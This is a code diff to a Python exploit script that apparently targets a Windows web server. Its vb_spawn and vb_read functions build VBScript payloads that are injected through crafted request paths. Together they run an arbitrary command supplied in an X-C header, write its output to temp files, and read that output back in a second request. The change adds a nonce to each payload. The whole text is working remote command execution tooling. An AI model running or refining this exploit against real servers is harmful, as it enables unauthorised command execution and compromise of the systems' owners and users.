@@ -297,7 +297,7 @@ def vb_body(nonce, quote=UQ, sep=LS):
     )
 
 
-def vb_spawn(quote=UQ, sep=LS):
+def vb_spawn(nonce="", quote=UQ, sep=LS):
     """Spawn payload: runs cmd from X-C header, output to temp files."""
     return (
         f'{quote},1){sep}'
@@ -309,9 +309,10 @@ def vb_spawn(quote=UQ, sep=LS):
         f'Sub R(__ctrl){sep}'
         f'#Const P=1{sep}'
         f'#EndIf{sep}'
+        f"'{nonce}"
     )
 
-def vb_read(quote=UQ, sep=LS):
+def vb_read(nonce="", quote=UQ, sep=LS):
     """Read payload: reads temp files and writes to response."""
     return (
         f'{quote},1){sep}'
@@ -327,6 +328,7 @@ def vb_read(quote=UQ, sep=LS):
         f'Sub R(__ctrl){sep}'
         f'#Const P=1{sep}'
         f'#EndIf{sep}'
+        f"'{nonce}"
     )
 
 def build_path_dinosn(vb, winsxs_dir, nonce=""):
@@ -572,7 +574,7 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     cmdline = f'/c ({cmd}) > %TEMP%\\o 2> %TEMP%\\e & echo NEMESIIS-END>>%TEMP%\\o'
     
     # Request 1: Spawn
-    vb_s = vb_spawn()
+    vb_s = vb_spawn(nonce)
     path_s = build_path_dinosn(vb_s, dname)
     
     # Add X-C header to raw_request
@@ -585,7 +587,7 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     time.sleep(0.5)
     
     # Request 2: Read
-    vb_r = vb_read()
+    vb_r = vb_read(nonce)
     path_r = build_path_dinosn(vb_r, dname)
     
     status2, headers2, body2 = do_req(url, path_r, timeout, verify)
